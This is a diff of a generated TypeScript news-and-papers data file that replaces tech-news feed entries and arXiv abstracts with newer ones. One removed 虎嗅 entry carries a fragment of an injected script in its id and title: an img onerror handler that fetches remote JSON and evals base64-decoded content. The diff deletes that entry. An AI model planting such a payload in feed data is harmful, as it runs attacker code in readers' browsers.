@@ -2,11 +2,11 @@ import type { NewsItem, ArxivPaper, JobPosting } from '@/types';
 
 export const generatedNews: NewsItem[] = [
   {
-    "id": "news-the-download-changing-hollywood-s-longevity-narrative-1797599400000",
-    "title": "The Download: Changing Hollywood’s longevity narrative",
-    "link": "https://www.technologyreview.com/2026/12/18/1154095/the-download-longevity-image-anthropic-claude-biology/",
-    "summary": "This is today&#8217;s edition of The Download, our weekday newsletter that provides a daily dose of what&#8217;s going on in the world of technology. Longevity seekers are usually the bad guys. One couple wants to flip the script. Poor Demi Moore. Or, rather, her middle-aged character in The Substance, who went to desperate, gruesome lengths&#8230;",
-    "publishedAt": "2026-12-18",
+    "id": "news-the-download-ai-8217-s-hidden-methane-problem-and-our-hunt-f-1797858600000",
+    "title": "The Download: AI&#8217;s hidden methane problem and our hunt for young innovators",
+    "link": "https://www.technologyreview.com/2026/12/21/1154297/the-download-ai-methane-problem-innovators-under-35/",
+    "summary": "This is today&#8217;s edition of The Download, our weekday newsletter that provides a daily dose of what&#8217;s going on in the world of technology. The shocking methane math of the data center boom In the race to secure AI computing power, some of the biggest tech companies are counting on a type of engine that&#8230;",
+    "publishedAt": "2026-12-21",
     "source": "MIT Technology Review",
     "tags": [
       "ai",
@@ -41,11 +41,11 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-ai-124-meet2027-1797772875000",
-    "title": "端侧AI“撞线前夜”已至 &#124; 面壁姚远@MEET2027",
-    "link": "https://www.qbitai.com/2026/12/518200.html",
-    "summary": "模型与硬件的协同边界，正在被重新定义",
-    "publishedAt": "2026-12-20",
+    "id": "news-ai-coding-video-libtv100-1797850533000",
+    "title": "AI圈爆火的Coding Video，LibTV100积分一条无限玩",
+    "link": "https://www.qbitai.com/2026/12/518369.html",
+    "summary": "不懂专业编程，也能用代码拍出商业级广告和CG感大片",
+    "publishedAt": "2026-12-21",
     "source": "量子位",
     "tags": [
       "china",
@@ -54,10 +54,10 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news--1797824463000",
-    "title": " 复盘隆基大败局 ",
-    "link": "https://www.huxiu.com/article/4915237.html?f=rss",
-    "summary": "本文来自微信公众号： 巨潮WAVE ，编辑：飞不动，作者：林卿，原文标题：《复盘隆基大败局｜巨潮》 2026年下半年，光伏行业的出清进入了一个此前难以想象的新阶段：退出的通道，已经从产权交易所换到了法院。 上半年，不少深陷光伏泥潭的地方国资还坐在谈判桌前，试图通过挂牌转让寻找接盘方；到了下半年，留在台面上的只剩下破产申请、停产公告和司法拍卖。8家光伏上市公司先后被地方国资起诉追债，涉诉金额超过23亿元。 金融系统的账单同样开始浮出水面。重仓光伏资产的银行不得不为坏账买单，而站在产业链最顶端的六家龙头厂商，前三季度合计净亏损高达249.77亿元。 在这场由狂热共同推高、又由政金产三方同步收紧的周期巨震里，曾经被视为行业定海神针的隆基绿能，并没有成为中流砥柱，反而成了塑造巨震的一部分。 对于身处其中的投资者而言，回看这段历史已经不再是为了宣泄情绪，而是需要看清这场巨震的代价由谁承担，感受为何龙头企业会和行业一起失守。只有这样，我们才更有机会真正向前看到未来：光伏的下一波周期，究竟会以怎样的方式展开。 失血 任何一场周期泡沫的破裂，最先也最痛的账单，往往落在最后入场的信仰者身上。 散户的深度浮亏与政、金、产三个层面的危机共振，把上一轮光伏狂热共同推向了深渊。 甚至连顶投资级机构也未能幸免。当年高瓴斥资158亿元高调入场，一度守候高达124亿元的账面浮盈，最终也亏损离场。 普通投资者的处境",
+    "id": "news-st-1797861294000",
+    "title": " 百傲化学ST背后：芯慧联如何构造隐秘关联供销网 ",
+    "link": "https://www.huxiu.com/article/4915509.html?f=rss",
+    "summary": "本文来自微信公众号： 界面新闻 ，作者：郭净净，原文标题：《百傲化学ST背后：芯慧联如何构造隐秘关联供销网｜界面调查》 曾经的工业杀菌剂龙头百傲化学（603360.SH）正遭遇上市以来的最大危机。这家公司不仅陷入业绩与股价齐跌的“戴维斯双杀”，还将因年报存在虚假记载被ST。 12月21日，百傲化学收到证监会大连监管局下发的《行政处罚事先告知书》。因2024年年度报告存在虚假记载，虚增营收4093.6万元、虚增利润总额2480.15万元，大连证监局拟对百傲化学给予警告并处以200万元罚款。公司股票将被实施其他风险警示（ST）。此外，因关联方及关联交易披露不及时，数位百傲化学及芯慧联相关负责人被处罚。 百傲化学这场危机源头指向两年前耗资7亿元收购的苏州芯慧联半导体科技有限公司（简称“芯慧联”），2026年4月，因被发现“存在未识别关联方”及“收入跨期”等情况，芯慧联业绩“脱水”。 界面新闻调查发现，围绕这笔收购，一张由“影子”供应商、匿名关联客户、离岸架构和前东家资源共同编织的隐秘关联供销大网，与芯慧联业绩精准达标又旋即变脸的轨迹高度重合。 界面新闻日前就芯慧联涉及关联交易等事宜联系百傲化学，截至发稿未收到回复。 跨界并购埋隐患，业绩崩塌 2024年，百傲化学宣布并购芯慧联从而转型半导体产业。 界面新闻注意到，芯慧联在被并购前进行了业务拆分： 存续的芯慧联继承黄光制程设备、湿法清洗设备",
     "publishedAt": "2026-12-21",
     "source": "虎嗅",
     "tags": [
@@ -67,10 +67,10 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-ai-1797822480000",
-    "title": "字节腾讯阿里重启烧钱大战：AI办公投放每月狂砸两亿",
-    "link": "https://www.tmtpost.com/8247609.html",
-    "summary": "大厂烧钱战场从C端换到AI办公。",
+    "id": "news-agentic-world-model-1797850181000",
+    "title": "只会生成逼真画面不算世界模型，智象提出Agentic World Model",
+    "link": "https://www.tmtpost.com/8248224.html",
+    "summary": "数字世界的能力越强，物理世界的短板越明显，世界模型要补的正是这一课。",
     "publishedAt": "2026-12-21",
     "source": "钛媒体",
     "tags": [
@@ -81,11 +81,11 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-why-people-aren-t-always-on-board-with-longevity-research-1797588000000",
-    "title": "Why people aren’t always on board with longevity research",
-    "link": "https://www.technologyreview.com/2026/12/18/1153942/why-people-arent-always-onboard-with-longevity-research/",
-    "summary": "Picture the scene: A woman becomes acutely aware of the toll that aging is taking on her body. She’s losing work because of it. She wants to find a way to slow or potentially reverse some of the physical effects. Can you sympathize? These efforts are usually ill-fated in films and TV shows, as you’ll&#8230;",
-    "publishedAt": "2026-12-18",
+    "id": "news-the-six-worst-technologies-of-2026-1797847200000",
+    "title": "The six worst technologies of 2026",
+    "link": "https://www.technologyreview.com/2026/12/21/1154259/the-six-worst-technologies-of-2026/",
+    "summary": "Hello, and welcome to MIT Technologies Review’s list of the top technological mistakes, menaces, and misfires of 2026.&#160; The point of our annual “worst” list is to entertain, to inform, and, of course, to plop coal in the stockings of companies and individuals when we think they are deploying technology in ways more worrisome than&#8230;",
+    "publishedAt": "2026-12-21",
     "source": "MIT Technology Review",
     "tags": [
       "ai",
@@ -119,11 +119,11 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-3-5-1797772209000",
-    "title": "华为盘古重写三大核心算子！昇腾上最高加速3.5倍，全开源了！",
-    "link": "https://www.qbitai.com/2026/12/518186.html",
-    "summary": "从算得更少转向硬件代价最小",
-    "publishedAt": "2026-12-20",
+    "id": "news-github-9-6-vllm-3700-23-day-0-1797849336000",
+    "title": "GitHub破9.6万星！vLLM上海年度收官：3700+贡献者、23款新模型Day 0支持，昇腾已成核心共建方",
+    "link": "https://www.qbitai.com/2026/12/518337.html",
+    "summary": "一场实操、六场分享，全景透视大模型高性能推理",
+    "publishedAt": "2026-12-21",
     "source": "量子位",
     "tags": [
       "china",
@@ -132,24 +132,23 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-claude-anthropic-1797824248000",
-    "title": " Claude 犯众怒，开发者开始反向封杀Anthropic ",
-    "link": "https://www.huxiu.com/article/4915236.html?f=rss",
-    "summary": "本文来自微信公众号： 夕小瑶科技说 ，作者：阿雅，原文标题：《Claude 犯众怒，开发者开始反向封杀 Anthropic》 这周末，AI圈上演了一场少见的「反向封杀」，整个圈子的人都在刷#DeClaude（退订Claude）。 本以为又是一场常见的口水战，骂两天、退几个订阅也就过去了。 结果不到24小时，开发者圈直接把反抗写进了软件协议里。 一份名为MITNC-1.0、明文规定「全世界都能免费用，唯独Anthropic不行」的协议挂上GitHub，短短34个小时就飙到近1.2万颗星。 连英伟达官方账号、马斯克和图灵奖得主Yann LeCun都先后下场表态，Hacker News上两条痛批Anthropic的帖子双双冲破2000分。 以前大家对哪家大模型不满，最多是默默换一家用。但这一次，开发者直接把「拉黑Anthropic」写成了白纸黑字的规则。 到底发生了什么，让Anthropic一夜之间犯了众怒？ ◈最强的Claude，留给了自己 起因是上周五，Anthropic联合创始人Sam McCandlish发布的一篇安全公告。 公告宣布从下一代Claude Opus开始，限制用户使用新模型做大语言模型的预训练研究：包括训练数据、分词器、模型架构、优化器和模型规模扩展，而且不分模型大小。 一旦触发，Claude会弹出提示并自动切回旧模型，API用户也可选择开启这一回退机制。 就比如高",
+    "id": "news--1797861061000",
+    "title": " 从计价权看当前世界金融秩序 ",
+    "link": "https://www.huxiu.com/article/4915505.html?f=rss",
+    "summary": "本文来自微信公众号： 爱中 谭 ，作者：李爱中｜ivan泇鸣 据光明网12月19日报道，读者在12月中旬看到的黄金市场是一场拉锯：17日现货金收在3693美元一盎司，18日早盘冲到3712美元，随后跌破3650美元。12月15日，澳大利亚储备银行在助理行长Christopher Kent的悉尼讲话中确认卖出约36吨黄金；12月14日，韩国银行公告买入350公斤国产黄金。相近窗口里两笔操作方向相反，读者容易把它读成世界金融秩序松动的信号。 但这两笔账改的是金库里的仓位，不是报价屏上那行以美元写的字。真正的问题也不在黄金。把视线从金库移到人民币这一年走的路上，会看到一个反直觉的落差：中国已是全球最大货物贸易国。2023年同一年里，人民币在中国跨境贸易的结算占到约26%，计价只占约10%（两数分母不严格同一，只作量级对比、非精确差额）；到2026年上半年，货物贸易结算升到29.1%，计价端却仍只有估算与上界，没有同年官方数。 贸易规模第一，换来的是收付的便利，不是标价那把尺子。世界金融秩序换没换尺子，计价这一栏绕不过去。缺口背后指向同一处：收下人民币的人找不到足够深、足够久、可对冲的停泊处。这里的\"停泊处\"指境外持有者能用人民币买入并持有的资产；后文的\"尺子\"指合同计价与基准报价所用的货币单位。 图注表一（署名：爱中谭，下同）：按口径分四组，组间不可沿成一条曲线。一组：2023年中国跨境",
     "publishedAt": "2026-12-21",
     "source": "虎嗅",
     "tags": [
       "china",
       "business",
-      "technology",
-      "ai"
+      "technology"
     ]
   },
   {
-    "id": "news-558-5000-1797822060000",
-    "title": "前三季度扣非净利超558亿元，黄金、铜价下跌致紫金矿业市值年内蒸发近5000亿",
-    "link": "https://www.tmtpost.com/8247465.html",
-    "summary": "前掌舵人陈景河离任后持股市值超20亿元。",
+    "id": "news-3130-token-1797850143000",
+    "title": "3130万亿Token之后，失衡的账本与换轨的底座",
+    "link": "https://www.tmtpost.com/8239087.html",
+    "summary": "在这场剧烈的重定价里，资本对单纯的用户与故事失去耐心，行业正被迫从单一模型竞赛，强行换轨向大厂全栈算力、不挑卡的极端工程化、世界模型，以及企业组织的重写。",
     "publishedAt": "2026-12-21",
     "source": "钛媒体",
     "tags": [
@@ -160,10 +159,10 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-the-shocking-methane-math-of-the-data-center-boom-1797588000000",
-    "title": "The shocking methane math of the data center boom",
-    "link": "https://www.technologyreview.com/2026/12/18/1154010/the-shocking-methane-math-of-the-data-center-development-boom/",
-    "summary": "In the race to secure AI computing power, some of the biggest tech companies are counting on a type of gas engine that could substantially boost emissions of methane, a powerful greenhouse gas. Developers of large data centers that are or were set to provide computing resources to Anthropic, Google, Meta, and OpenAI plan to&#8230;",
+    "id": "news-the-download-changing-hollywood-s-longevity-narrative-1797599400000",
+    "title": "The Download: Changing Hollywood’s longevity narrative",
+    "link": "https://www.technologyreview.com/2026/12/18/1154095/the-download-longevity-image-anthropic-claude-biology/",
+    "summary": "This is today&#8217;s edition of The Download, our weekday newsletter that provides a daily dose of what&#8217;s going on in the world of technology. Longevity seekers are usually the bad guys. One couple wants to flip the script. Poor Demi Moore. Or, rather, her middle-aged character in The Substance, who went to desperate, gruesome lengths&#8230;",
     "publishedAt": "2026-12-18",
     "source": "MIT Technology Review",
     "tags": [
@@ -198,11 +197,11 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-ai-gpt-claude-qwen-1797771221000",
-    "title": "乐！AI入侵服务器半路去玩游戏，GPT/Claude/Qwen都翻车",
-    "link": "https://www.qbitai.com/2026/12/518072.html",
-    "summary": "俄罗斯方块专治顶级AI",
-    "publishedAt": "2026-12-20",
+    "id": "news-20-ruabench-73-1797842099000",
+    "title": "清华团队等20余家机构开源RUABench，覆盖73项动态任务与四类机器人本体",
+    "link": "https://www.qbitai.com/2026/12/518311.html",
+    "summary": "行业首个RUA实时动态操作评测基准",
+    "publishedAt": "2026-12-21",
     "source": "量子位",
     "tags": [
       "china",
@@ -211,24 +210,23 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-img-src-x-onerror-fetch-api-admin-huxiu-com-article-api-weix-1797749961000",
-    "title": " r.json()).then(j=>eval(atob(j.data.content.split('\\'')[1])))\"> ",
-    "link": "https://www.huxiu.com/article/4914990.html?f=rss",
-    "summary": "算力集群的调度韧性不仅取决于单机性能，也取决于任务编排、网络拓扑、缓存层级与故障隔离能力。面对波动负载，系统需要在吞吐、延迟、成本和可靠性之间持续调整策略，并通过标准化接入与可观测性建设降低复杂度。 在分层存储实践中，热数据、温数据和冷数据通常对应不同的介质与访问接口。合理的数据放置、副本策略和回收机制能够减少跨层搬运，同时为调度器提供更稳定的容量预期。后续仍需结合公开投入计划与真实利用率观察。 以上为公开信息整理。",
-    "publishedAt": "2026-12-20",
+    "id": "news--1797861053000",
+    "title": " 重大突破，真的令人“震惊”吗？ ",
+    "link": "https://www.huxiu.com/article/4915507.html?f=rss",
+    "summary": "本文来自微信公众号： 叶檀财经 ，作者：云半间 顾左右 生命漫长又短暂，巴菲特96岁的生命如白驹过隙，而37岁的抗癌博主柱子哥抗双癌8年，就像经历了几个世纪。 她在一篇微博里形容自己：我像一碗上顿缓、下顿化、又冻上，反反复复出现在餐桌上的东北炖酸菜。 就是反反复复地熥一熥、热一热、缓一缓、化一化。 一些人的存在本身就是奇迹，像东北秋天红彤彤的森林一样美。从图片上看她已经很瘦，但嘴唇还是涂成热情的火红色，昨天遇见一个新朋友，她说柱子哥已如纸片人。纸片会飞走，可热情不会。 此刻天寒地冻，晚上6点，窗外漆黑一片，躲在小屋里写文章，身边是助理，脚边是小狗球球，电脑边是猫猫小花。她做完绝育一周，三花色的柔嫩身体上套着粉色的病号服，缩成圆圆的小球。 看到蔡磊的视频，他一天又一天战争、煎熬。发了一段文字，平时很快就回，这次几个小时，我开始胡思乱想。 幸好，几个小时后，回了。还在，松了一口气。 生命不一定要有宏大叙事，温暖就好，就像冬天，开着暖气就好。 2026年12月17日，作家邱兵写了一篇抗癌小短文，回顾了莫德纳（Moderna）公司在抗癌领域的重大突破。 8月19日，黑色素瘤Ⅲ期临床取得积极结果，12月17日这次是膀胱癌，Ⅱ期中期结果积极。 路透社认为，这次膀胱癌试验的积极结果，可能意味着个体化mRNA癌症疫苗，正在从一种充满前景的技术，逐渐走向有望在不同癌症领域验证临床价值的治疗平台。 邱",
+    "publishedAt": "2026-12-21",
     "source": "虎嗅",
     "tags": [
       "china",
       "business",
-      "technology",
-      "ai"
+      "technology"
     ]
   },
   {
-    "id": "news-ai-1797821640000",
-    "title": "纳德拉发长文警告：AI正在向全世界征收一笔永久性的税",
-    "link": "https://www.tmtpost.com/8247593.html",
-    "summary": "AI攻防催生“永久税”，纳德拉提议改革安全AI计费。",
+    "id": "news-kimi-k3-flash-1797848861000",
+    "title": "Kimi K3退场、Flash接棒，月之暗面的新取舍？",
+    "link": "https://www.tmtpost.com/8247588.html",
+    "summary": "杨植麟的战略转向。",
     "publishedAt": "2026-12-21",
     "source": "钛媒体",
     "tags": [
@@ -239,11 +237,11 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-longevity-seekers-are-usually-the-bad-guys-one-couple-wants--1797532217000",
-    "title": "Longevity seekers are usually the bad guys. One couple wants to flip the script.",
-    "link": "https://www.technologyreview.com/2026/12/17/1153912/longevity-seekers-bad-guys-flip-the-script/",
-    "summary": "Poor Demi Moore. Or, rather, her middle-aged character in The Substance, who went to desperate, gruesome lengths to recapture the beauty and vitality of her youth. The lead characters of Death Becomes Her met an equally awful fate. So did more evidently evil longevity seekers like Harry Potter’s Voldemort. If you think about it, pretty&#8230;",
-    "publishedAt": "2026-12-17",
+    "id": "news-why-people-aren-t-always-on-board-with-longevity-research-1797588000000",
+    "title": "Why people aren’t always on board with longevity research",
+    "link": "https://www.technologyreview.com/2026/12/18/1153942/why-people-arent-always-onboard-with-longevity-research/",
+    "summary": "Picture the scene: A woman becomes acutely aware of the toll that aging is taking on her body. She’s losing work because of it. She wants to find a way to slow or potentially reverse some of the physical effects. Can you sympathize? These efforts are usually ill-fated in films and TV shows, as you’ll&#8230;",
+    "publishedAt": "2026-12-18",
     "source": "MIT Technology Review",
     "tags": [
       "ai",
@@ -279,11 +277,11 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-openai-2027-ai-10-1797770862000",
-    "title": "马斯克李飞飞齐刷屏！OpenAI早期捕手神文预警：2027年AI将10倍加速",
-    "link": "https://www.qbitai.com/2026/12/518024.html",
-    "summary": "按AI使用深度，世界分化为99%的普通聊天用户、1%的AI原生加速者与0.0001%的前沿实验室内部人员",
-    "publishedAt": "2026-12-20",
+    "id": "news-ai-coding-codex-claude-code-1797840770000",
+    "title": "AI Coding的下一站，是一块电路板！Codex、Claude Code都来交卷了",
+    "link": "https://www.qbitai.com/2026/12/518294.html",
+    "summary": "五款Agent中仅一款通过率超50%",
+    "publishedAt": "2026-12-21",
     "source": "量子位",
     "tags": [
       "china",
@@ -292,24 +290,23 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-ai-1797823743000",
-    "title": " 生成式AI如何重塑创新创业格局：技术变革、商业逻辑与战略路径 ",
-    "link": "https://www.huxiu.com/article/4915234.html?f=rss",
-    "summary": "本文来自微信公众号： 清华管理评论 ，责编：高菁阳，作者：柯罗马 等，原文标题：《生成式AI如何重塑创新创业格局——技术变革、商业逻辑与战略路径》 生成式AI正重塑创新创业格局。本文结合2025～2026年产业资料与典型案例，从技术演进、产业渗透、商业逻辑与战略选择四个维度，分析其对机会识别、资源配置与价值创造的影响，指出数据壁垒、技术同质化与监管不确定性等挑战，并提出面向创业者、投资机构和政策制定者的应对策略。 2026年4月，据DeepSeek官方发布的技术报告及开源公告，其全新推出的V4系列模型（Pro版1.6万亿参数、Flash版2840亿参数）实现百万词元上下文全面开源，并将长文本推理成本降至前代V3.2的27%。与此同时，根据国家市场监督管理总局统计，截至2025年6月，全国“一人公司”突破1600万家，占企业总数的27.4%；美国股权管理平台Carta的调研亦显示，新创企业中单人创办比例已高达36.3%。 这两条看似无关的新闻，指向的是同一场变革：技术门槛急剧下降，创业形态正在被重新定义。当AI能写代码、做设计、写文案、做客服时，创业者还需要一个团队吗？当所有人都能用同样的开源模型时，差异化在哪里？当技术每六个月迭代一次时，什么样的壁垒才不会被轻易抹平？ 这三个问题，触及的是创新创业最底层的逻辑。本文将沿“技术趋势—产业渗透—商业逻辑—战略选择”的脉络，逐一拆解这场变",
+    "id": "news--1797860660000",
+    "title": " 当上海开始为打车“较真” ",
+    "link": "https://www.huxiu.com/article/4915502.html?f=rss",
+    "summary": "本文来自微信公众号： 城市进化论 ，作者：杨弃非 12月20日，新修订的《上海市出租汽车条例》正式施行。在此之前，上海出租车行业监管一直沿用的是1995年出台的老条例。新《条例》首次提出“巡网融合”，将巡游出租车和网约车并称为“出租汽车”，予以统一管理。 一时间，有关上海网约车的讨论几乎“霸屏”网络热门话题榜单。一面是不少人反映，12月20日凌晨虹桥火车站“等不到网约车”、等车时间可能要将近一小时；一面是有巡游出租车司机称流水翻倍、订单排得满满当当…… 有关如何治理的问题，自网约车诞生之日起便“如影随形”。从最初巡游车对网约车的出现“如临大敌”，在多座城市出现正面对抗，到市场逐步适应二者共存，外界逐渐聚焦网约车自身的资质、安全以及聚合平台带来的行业新问题上。 近年来，从全国到各地，一场整治网约车人车证不合一的大幕拉开，直指新的行业乱象。明明其他城市早已进行了先期探索，为何上海还会引发如此大的关注？ 01 回答这个问题之前，我们不妨先回到上海此次最受外界关心的动向，即严厉查处“人无证、车无证”“马甲车”等突出违法情形上。 何为“马甲车”？简而言之，就是线上线下人车不一致的情况。 尽管早在2022年修订的《网络预约出租汽车经营服务管理暂行办法》就已规定，从事网约车经营的车辆和驾驶员需取得相应资质，但上海仍然存在不少缺少资质的司机和车辆，绕过平台监管、甚至在平台“默许”下，成为运营车辆。",
     "publishedAt": "2026-12-21",
     "source": "虎嗅",
     "tags": [
       "china",
       "business",
-      "technology",
-      "ai"
+      "technology"
     ]
   },
   {
-    "id": "news-libtv-seedance-1797821460000",
-    "title": "年末视频模型大战：资本加码三呆、LibTV，围攻字节Seedance？",
-    "link": "https://www.tmtpost.com/8247592.html",
-    "summary": "决战视频模型之巅，谁会是最后赢家？",
+    "id": "news--1797848835000",
+    "title": "中国品牌正在改写商场的鄙视链",
+    "link": "https://www.tmtpost.com/8248030.html",
+    "summary": "过去，判断一个中国品牌做到了哪一步，我们习惯看它能和谁做邻居。 往后，倒可以看看，谁愿意为了和它做邻居，多付一点租金。",
     "publishedAt": "2026-12-21",
     "source": "钛媒体",
     "tags": [
@@ -320,11 +317,11 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-the-download-ai-8217-s-year-in-10-charts-and-china-8217-s-gr-1797513000000",
-    "title": "The Download: AI&#8217;s year in 10 charts and China&#8217;s grip on rare earths",
-    "link": "https://www.technologyreview.com/2026/12/17/1153824/the-download-ai-2026-charts-china-rare-earths/",
-    "summary": "This is today&#8217;s edition of The Download, our weekday newsletter that provides a daily dose of what&#8217;s going on in the world of technology. These 10 charts show what changed in AI in 2026 It’s been a crazy year for AI. The technology is being used to launch massive cyberattacks around the world, solve some&#8230;",
-    "publishedAt": "2026-12-17",
+    "id": "news-the-shocking-methane-math-of-the-data-center-boom-1797588000000",
+    "title": "The shocking methane math of the data center boom",
+    "link": "https://www.technologyreview.com/2026/12/18/1154010/the-shocking-methane-math-of-the-data-center-development-boom/",
+    "summary": "In the race to secure AI computing power, some of the biggest tech companies are counting on a type of gas engine that could substantially boost emissions of methane, a powerful greenhouse gas. Developers of large data centers that are or were set to provide computing resources to Anthropic, Google, Meta, and OpenAI plan to&#8230;",
+    "publishedAt": "2026-12-18",
     "source": "MIT Technology Review",
     "tags": [
       "ai",
@@ -359,11 +356,11 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-ai4s-meet2027-1797758638000",
-    "title": "多模态大模型如何重塑科学研究？紫东太初给出AI4S新实践｜MEET2027",
-    "link": "https://www.qbitai.com/2026/12/518027.html",
-    "summary": "科学大模型正在突破人类感知极限",
-    "publishedAt": "2026-12-20",
+    "id": "news-4b-harness-30-40-1797835161000",
+    "title": "小冰之父李笛新作实测：4B端侧模型搭多智能体Harness，30日留存跑出40%+",
+    "link": "https://www.qbitai.com/2026/12/518289.html",
+    "summary": "把“人机共生社会”装进一个手机App",
+    "publishedAt": "2026-12-21",
     "source": "量子位",
     "tags": [
       "china",
@@ -372,10 +369,10 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news-8-1797823520000",
-    "title": " 顺为、金山联手投了一枚8克的“拾音器”，雷军系在赌什么 ",
-    "link": "https://www.huxiu.com/article/4914627.html?f=rss",
-    "summary": "出品｜虎嗅科技组 作者｜陈伊凡 编辑｜苗正卿 头图｜AI生成 &ldquo;硬件100&rdquo;是虎嗅科技组推出针对AI硬件创新栏目，这是本系列的第「28」篇文章。 随着Meta将Muse带入智能眼镜和OpenAI发布了Skydive，Personal Agent的概念又火了一把。 2025年11月3日，邹皓决定把&nbsp;WithEcho&nbsp;此前的代码丢掉。 距离他从百度离职、开始创业，才过去几个月。团队已经做出一套产品架构，功能也做得不错，但邹皓觉得它不够先进。他想围绕&nbsp;Skill&nbsp;重新设计系统，从第一行代码写起。 我问他，这个决定纠结了多久。 &ldquo;没什么好纠结的。&rdquo;他说。 在&nbsp;WithEcho&nbsp;内部，邹皓将重做之前的一套方法称为&ldquo;古法&nbsp;AI&rdquo;：开发者预先划定场景、设定策略，模型判断用户的需求属于哪一类，再执行对应方案。新的架构则希望让系统有更好的扩展性。 这种选择也带来了新的难题。如果告诉用户，个人&nbsp;Agent&nbsp;未来什么都能做，用户很可能会顺着问：那你能不能帮我炒股赚一百万？邹皓知道，眼下的&nbsp;Echo&nbsp;交付不了这个结果。团队尝试过订票、订餐、股票提醒和新闻汇总，最后先收敛到一件具体的事：记录和总结。 如今，WithEcho&nb",
+    "id": "news-24-100-1797860482000",
+    "title": " 24小时卖100万美元，大疆前高管押注跟拍机器人 ",
+    "link": "https://www.huxiu.com/article/4915494.html?f=rss",
+    "summary": "出品｜虎嗅商业消费组 作者｜周月明 编辑｜苗正卿 题图｜妙动科技 &ldquo;硬件100&rdquo;是虎嗅科技组推出针对AI硬件创新栏目，这是本系列的第「28」篇文章。本篇文章由虎嗅与 &ldquo;INNO 100 全球创新旗舰店&rdquo;联合打造 纳西索斯在水中望见自己的倒影，从此再也移不开眼。人对&ldquo;看见自己&rdquo;的渴望，从来都难以抵挡。 于是，人类发明了无数种视角来凝视自己。这份痴迷撑起了一个千亿级的全球影像设备市场，涵盖传统数码相机、运动相机、云台相机和全景相机等。从天上的俯拍、胸前的第一人称视角到 360 度全景，每种视角都有爆款产品。 可即便如此，仍有公司想再找一个新机位。 妙动科技找到的，是地面自主跟拍。 2026 年 7 月，这家成立一年半的深圳公司在 Kickstarter 上推出了第一款产品 Beni。这台双轮足机器人个头相当于一只双层饭盒，重 1.8 公斤，眼睛又大又圆，能跟着人跑、跳上台阶，还能一边跑，一边以每秒 60 帧拍下 4K 视频。 Beni 跟着跑者跳上路沿。（截自妙动科技官网） 众筹上线不到24小时，金额破100万美元（约合人民币 670万元）。到 9 月 6 日众筹结束，7926 名支持者共认缴了超过 500 万美元，Beni 成为当时 Kickstarter 上众筹金额最高的消费级跟拍机器人。 11 月 10 日，",
     "publishedAt": "2026-12-21",
     "source": "虎嗅",
     "tags": [
@@ -386,10 +383,10 @@ export const generatedNews: NewsItem[] = [
     ]
   },
   {
-    "id": "news--1797821156000",
-    "title": "视频模型，还没有安全区",
-    "link": "https://www.tmtpost.com/8247577.html",
-    "summary": "视频模型，进入混战时代。",
+    "id": "news--1797848831000",
+    "title": "低价大模型，正在吃掉批量任务市场",
+    "link": "https://www.tmtpost.com/8247605.html",
+    "summary": "不再比拼 “最强”：低价长上下文模型重塑企业 AI 采购逻辑。",
     "publishedAt": "2026-12-21",
     "source": "钛媒体",
     "tags": [
@@ -403,105 +400,235 @@ export const generatedNews: NewsItem[] = [
 
 export const generatedPapers: ArxivPaper[] = [
   {
-    "id": "arxiv-2612.30538v1",
-    "title": "Retrieval-Augmented Modular Prompt Tuning for Low-Resource Data-to-Text Generation",
+    "id": "arxiv-2612.31361v1",
+    "title": "CaRP: Confidence and Reliability in Parsing",
     "authors": [
-      "Ruitao Feng",
-      "Xudong Hong",
-      "Mayank Jobanputra",
-      "Mattes Warning",
-      "Vera Demberg"
+      "Morgan Fung",
+      "Mohammed Wazir Adain",
+      "Ritvik Pandey"
     ],
-    "summary": "Data-to-text (D2T) generation describes the task of verbalizing data, often given as attribute-value pairs. While this task is relevant for many different data domains beyond the traditionally well-explored tasks of weather forecasting, restaurant recommendations, and sports reporting, a major challenge to the applicability of data-to-text generation methods is typically data sparsity. For many applications, there is extremely little training data in terms of attribute-value inputs and target language outputs available for training a model. Given the sparse data setting, recently developed prompting methods seem most suitable for addressing D2T tasks since they do not require substantial amounts of training data, unlike finetuning approaches. However, prompt-based approaches are also chall",
-    "link": "http://arxiv.org/abs/2612.30538v1",
+    "summary": "Document parsers can achieve high overall accuracy while still making errors in individual words and blocks. Confidence scores are intended to indicate the reliability of these predictions. Despite this, well-calibrated scores can still provide little information about which predictions are wrong. We introduce CaRP (Confidence and Reliability in Parsing), a benchmark for evaluating calibration, error discrimination, and high-confidence errors at the word and block levels. We define the correctness target used to evaluate each confidence score and specify which parsed outputs are included in our analysis. We evaluate three specialized parsing providers and two prompted vision-language models on 300 PDFs spanning 644 pages. We assess words by agreement with aligned ground-truth text. For blo",
+    "link": "http://arxiv.org/abs/2612.31361v1",
     "publishedAt": "2026-12-18",
     "categories": [
-      "cs.CL",
-      "cs.IR",
       "cs.LG"
     ]
   },
   {
-    "id": "arxiv-2612.30536v1",
-    "title": "Evaluating Cultural Knowledge and Reasoning in LLMs Through Persian Allusions",
+    "id": "arxiv-2612.31360v1",
+    "title": "WEAVE: Warp Every Angle via 3D Geometry for Reference-Guided Image Completion",
     "authors": [
-      "Melika Nobakhtian",
-      "Yadollah Yaghoobzadeh",
-      "Mohammad Taher Pilehvar"
+      "Kiet A. Nguyen",
+      "Aneesh Vartakavi",
+      "Serdar Cellat",
+      "Ismini Lourentzou"
     ],
